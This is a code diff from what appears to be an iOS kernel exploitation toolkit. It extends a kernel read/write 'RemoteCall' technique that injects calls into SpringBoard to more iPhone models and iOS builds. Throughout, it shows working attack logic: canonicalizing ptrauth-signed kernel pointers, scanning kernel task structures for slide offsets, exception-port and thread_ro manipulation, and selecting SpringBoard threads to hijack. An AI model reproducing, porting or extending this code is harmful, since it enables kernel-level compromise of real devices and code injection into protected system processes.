@@ -94,14 +94,16 @@ BOOL TerminusDuoCleanupRequiresReboot(void) {
     return gRCDuoCleanupRequiresReboot;
 }
 
-/* iPhone16,2 / 24A446 keeps the older 0xfffffff... kernel layout whose VA
- * is 39 bits wide (the same layout the 24B156 legacy code documents).  The
- * 0xfffffe... A18/A19 targets use a 42-bit VA.  Canonicalizing with the
- * wrong width turns a ptrauth-signed pointer into a non-kernel value:
- * 0x43b4d965fc689380 -> 39-bit 0xffffffe5fc689380 (valid), 42-bit 0x165fc689380. */
+/* iPhone16,2 and iPhone17,3 / 24A446 keep the older 0xfffffff... kernel
+ * layout whose VA is 39 bits wide (the same layout the 24B156 legacy code
+ * documents). The 0xfffffe... targets use a 42-bit VA. Canonicalizing with
+ * the wrong width turns a ptrauth-signed pointer into a non-kernel value:
+ * 0x43b4d965fc689380 -> 39-bit 0xffffffe5fc689380 (valid), 42-bit
+ * 0x165fc689380. */
 static BOOL RCIsOldKernelVALayout(void) {
     KRWDuoRemoteCallTarget target = KRWDuoRemoteCallCurrentTarget();
     return target == KRWDuoRemoteCallTarget24A446H18Phone16 ||
+        target == KRWDuoRemoteCallTarget24A446IPhone16 ||
         target == KRWDuoRemoteCallTarget24B156A13;
 }
 static uint64_t RCVAMask(void) {
@@ -439,14 +441,25 @@ static BOOL RCDuoIssueMutexWake(RCDuoMutexWakeContext *context,
     RCLog(logger, @"RC DUO IO phase=mutex-wake state=begin owner=dedicated-thread");
     atomic_store_explicit(&context->phase, RCDuoMutexWakeRun,
                           memory_order_release);
-    for (unsigned tick = 0; tick < 500; ++tick) {
+    
+    BOOL released = NO;
+    int kr = KERN_FAILURE;
+    
+    for (unsigned tick = 0; tick < 100; ++tick) {
         if (atomic_load_explicit(&context->phase, memory_order_acquire) ==
-            RCDuoMutexWakeDone) break;
-        usleep(10000);
+            RCDuoMutexWakeDone) {
+            released = YES;
+            break;
+        }
+        usleep(50000); // 50ms * 100 = 5 seconds
+        
+        // Log every second to show we are still waiting
+        if (tick % 20 == 0 && tick > 0) {
+            RCLog(logger, @"RC DUO IO phase=mutex-wake state=waiting tick=%u", tick);
+        }
     }
-    int phase = atomic_load_explicit(&context->phase, memory_order_acquire);
-    int kr = atomic_load_explicit(&context->result, memory_order_relaxed);
-    BOOL released = phase == RCDuoMutexWakeDone;
+    
+    kr = atomic_load_explicit(&context->result, memory_order_relaxed);
     if (wakeThreadReleased) *wakeThreadReleased = released;
     RCLog(logger,
         @"RC DUO IO phase=mutex-wake state=done result=0x%x released=%d",
@@ -1294,17 +1307,19 @@ static BOOL RCDyldSlideForAddress(const void *address, intptr_t *slideOut) {
 }
 
 /*
- * A13 / 24B156 caches the shared-region slide in the task at an offset this
- * generation's working RemoteCall record does not publish.  Discover it once
+ * The legacy 39-bit targets cache the shared-region slide in the task at an
+ * offset that is not identical across every kernel generation. Discover it
  * from the app's own dyld slide (the same value SpringBoard caches): scan the
- * task struct for that 32-bit value and install the offset in the A13 table.
- * The self task is live and the read session is open; the scan is bounded.
+ * task struct for that 32-bit value and install the offset in the active
+ * target table. The self task is live and the read session is open; the scan
+ * is bounded.
  */
-static void RCDiscoverA13TaskSharedSlideOffset(uint64_t selfTask,
-                                               uint64_t targetTask,
-                                               krw_log_block_t logger) {
-    if (KRWDuoRemoteCallCurrentTarget() !=
-            KRWDuoRemoteCallTarget24B156A13 ||
+static void RCDiscoverTaskSharedSlideOffset(uint64_t selfTask,
+                                            uint64_t targetTask,
+                                            krw_log_block_t logger) {
+    KRWDuoRemoteCallTarget target = KRWDuoRemoteCallCurrentTarget();
+    if ((target != KRWDuoRemoteCallTarget24B156A13 &&
+         target != KRWDuoRemoteCallTarget24A446IPhone16) ||
         TerminusResolvedTaskSharedSlideOffset != 0 ||
         !RCIsKernelPointer(selfTask) || !RCIsKernelPointer(targetTask)) {
         return;
@@ -1313,7 +1328,7 @@ static void RCDiscoverA13TaskSharedSlideOffset(uint64_t selfTask,
     intptr_t dyldSlide = 0;
     if (!getpidSymbol || !RCDyldSlideForAddress(getpidSymbol, &dyldSlide) ||
         dyldSlide <= 0 || (uint64_t)dyldSlide > UINT32_MAX) {
-        RCLog(logger, @"RC DUO A13 SHARED_SLIDE scan_unavailable");
+        RCLog(logger, @"RC DUO SHARED_SLIDE scan_unavailable");
         return;
     }
     uint32_t expected = (uint32_t)dyldSlide;
@@ -1332,13 +1347,13 @@ static void RCDiscoverA13TaskSharedSlideOffset(uint64_t selfTask,
             TerminusResolvedTaskSharedSlideOffset = (uint32_t)off;
             (void)KRWDuoRemoteCallOffsetsForCurrentTarget();
             RCLog(logger,
-                  @"RC DUO A13 SHARED_SLIDE offset=0x%x self=0x%x target=0x%x expected=0x%x",
+                  @"RC DUO SHARED_SLIDE offset=0x%x self=0x%x target=0x%x expected=0x%x",
                   (unsigned)off, selfValue, targetValue, expected);
             return;
         }
     }
     RCLog(logger,
-          @"RC DUO A13 SHARED_SLIDE not_found expected=0x%x selfTask=0x%016llx targetTask=0x%016llx",
+          @"RC DUO SHARED_SLIDE not_found expected=0x%x selfTask=0x%016llx targetTask=0x%016llx",
           expected, (unsigned long long)selfTask,
           (unsigned long long)targetTask);
 }
@@ -6851,24 +6866,44 @@ static BOOL RCSetExceptionPortWithTRODance(
     readSessionOpen = YES;
     if (!RCResolvePortKobject(selfTask, wakeMach, &wakeThread, error) ||
         !RCRead32(wakeThread + o->thread_ctid, &ownerCtid, error,
-                  @"dedicated mutex-wake owner ctid") ||
-        !RCRead64(dummyThread + o->thread_mutex_lck_mtx_data,
-                  &dummyMutex, error, @"initial dummy TRO mutex")) {
+                  @"dedicated mutex-wake owner ctid")) {
         if (error && !*error) *error = RCError(49,
             @"dedicated mutex wake thread did not become ready");
         goto cleanup;
     }
     if (!RCReadSessionEnd(error, @"TRO wake resolution")) goto cleanup;
     readSessionOpen = NO;
+
     if (ownerCtid == 0 || ownerCtid >= UINT32_C(0x40000000)) {
         if (error) *error = RCError(49, [NSString stringWithFormat:
             @"wake owner CTID 0x%x does not satisfy max-store ordering",
             ownerCtid]);
         goto cleanup;
     }
-    if (dummyMutex != 0) {
+
+    /* Wait for the dummy mutex to clear. On iPhone 16 (H18), SpringBoard
+     * activity often holds this mutex during initialization. */
+    BOOL observedSafeMutex = NO;
+    dummyMutex = 0;
+    for (unsigned attempt = 1; attempt <= 100; ++attempt) {
+        if (!RCRead64(dummyThread + o->thread_mutex_lck_mtx_data,
+                      &dummyMutex, error, @"initial dummy TRO mutex")) {
+            goto cleanup;
+        }
+        if (dummyMutex == 0) {
+            observedSafeMutex = YES;
+            break;
+        }
+        if (attempt % 20 == 0) {
+            RCLog(logger, @"RC DUO ARM mutex_wait attempt=%u value=0x%016llx",
+                  attempt, dummyMutex);
+        }
+        usleep(50000); // 50ms * 100 = 5s total patience
+    }
+
+    if (!observedSafeMutex) {
         if (error) *error = RCError(49, [NSString stringWithFormat:
-            @"dummy TRO mutex was not initially clear: 0x%016llx",
+            @"dummy TRO mutex was not initially clear after 5s: 0x%016llx",
             dummyMutex]);
         goto cleanup;
     }
@@ -10714,7 +10749,7 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
     RCDeriveProcTaskOffset(targetProc);
     selfTask = selfProc + o->proc_task;
     targetTask = targetProc + o->proc_task;
-    RCDiscoverA13TaskSharedSlideOffset(selfTask, targetTask, logger);
+    RCDiscoverTaskSharedSlideOffset(selfTask, targetTask, logger);
     if (!RCRead32(selfTask + o->task_shared_region_slide,
                   &selfSharedCacheSlide, &operationError,
                   @"remote-call self shared-cache slide") ||
@@ -10742,21 +10777,101 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay, BOOL runFiveIcon,
                        &operationError, @"SpringBoard first thread")) {
         goto cleanup;
     }
+    uint64_t firstThreadForFallback = targetThread;
     if (targetNonMain) {
-        uint64_t firstThread = targetThread;
+        uint64_t firstThread = firstThreadForFallback;
         uint64_t secondThread = 0;
         if (!RCReadPointer(firstThread + o->thread_task_threads, &secondThread,
                            &operationError, @"SpringBoard second thread") ||
             !secondThread) {
-            if (!operationError) operationError = RCError(41,
-                @"SpringBoard has no non-main target thread");
+            RCLog(logger, @"RC DUO TARGET_SELECT fallback=main_thread reason=no_second_thread");
+            targetThread = firstThread;
+            targetExpectedPrev = targetListHead;
+        } else {
+            targetThread = secondThread;
+            targetExpectedPrev = firstThread;
+        }
+    }
+
+    /*
+     * SpringBoard can legitimately have AST_GUARD pending on the first
+     * non-main worker selected by the list order. That is not our guard and
+     * must never be cleared. Walk the live thread list to the next candidate
+     * instead; the existing owner/task/predecessor checks below still prove
+     * the selected thread belongs to SpringBoard before any write occurs.
+     */
+    const uint64_t astWordOffsetForSelection = o->thread_ast & ~7U;
+    const uint64_t astBitForSelection =
+        (uint64_t)RCASTGuard << ((o->thread_ast & 7U) * 8U);
+    BOOL cleanThreadSelected = NO;
+    unsigned candidateCount = 0;
+    uint64_t selectionThread = targetThread;
+    uint64_t selectionExpectedPrev = targetExpectedPrev;
+    for (unsigned candidateIndex = 0;
+         candidateIndex < 64 && selectionThread;
+         ++candidateIndex) {
+        ++candidateCount;
+        uint64_t candidateASTWord = 0;
+        if (!RCRead64(selectionThread + astWordOffsetForSelection,
+                      &candidateASTWord, &operationError,
+                      @"SpringBoard candidate AST")) {
             goto cleanup;
         }
-        targetThread = secondThread;
-        /* This kernel's thread_task_threads prev link stores the previous
-         * thread pointer for non-first threads (the first thread's prev is
-         * the task's thread-list head address). */
-        targetExpectedPrev = firstThread;
+        if ((candidateASTWord & astBitForSelection) == 0) {
+            targetThread = selectionThread;
+            targetExpectedPrev = selectionExpectedPrev;
+            cleanThreadSelected = YES;
+            break;
+        }
+
+        RCLog(logger,
+              @"RC DUO TARGET_SELECT skip thread=0x%016llx ast=0x%016llx reason=AST_GUARD",
+              selectionThread, candidateASTWord);
+        uint64_t nextThread = 0;
+        if (!RCReadPointer(selectionThread + o->thread_task_threads,
+                           &nextThread, &operationError,
+                           @"SpringBoard next thread")) {
+            goto cleanup;
+        }
+        if (!nextThread ||
+            RCCanonicalize(nextThread) == RCCanonicalize(targetListHead)) {
+            break;
+        }
+        selectionExpectedPrev = selectionThread;
+        selectionThread = nextThread;
+    }
+    /*
+     * If every non-main candidate was already carrying AST_GUARD, inspect the
+     * verified first thread as a last-resort candidate. We never clear or
+     * rewrite a pre-existing AST bit; this only avoids rejecting a clean
+     * SpringBoard thread because the preferred worker is guarded.
+     */
+    if (!cleanThreadSelected && targetNonMain && firstThreadForFallback) {
+        uint64_t firstASTWord = 0;
+        ++candidateCount;
+        if (!RCRead64(firstThreadForFallback + astWordOffsetForSelection,
+                      &firstASTWord, &operationError,
+                      @"SpringBoard first-thread AST fallback")) {
+            goto cleanup;
+        }
+        RCLog(logger,
+              @"RC DUO TARGET_SELECT fallback_first thread=0x%016llx ast=0x%016llx clean=%d",
+              firstThreadForFallback, firstASTWord,
+              (firstASTWord & astBitForSelection) == 0);
+        if ((firstASTWord & astBitForSelection) == 0) {
+            targetThread = firstThreadForFallback;
+            targetExpectedPrev = targetListHead;
+            cleanThreadSelected = YES;
+        }
+    }
+    if (!cleanThreadSelected) {
+        RCLog(logger,
+              @"RC DUO TARGET_SELECT no_clean nonMain=%d scanned=%u ast_offset=0x%x ast_bit=0x%016llx",
+              targetNonMain, candidateCount, o->thread_ast,
+              astBitForSelection);
+        operationError = RCError(63,
+            @"SpringBoard had no clean thread available for RemoteCall");
+        goto cleanup;
     }
     if (!RCReadPointer(targetThread + o->thread_t_tro, &targetTro,
                        &operationError, @"SpringBoard thread_ro") ||
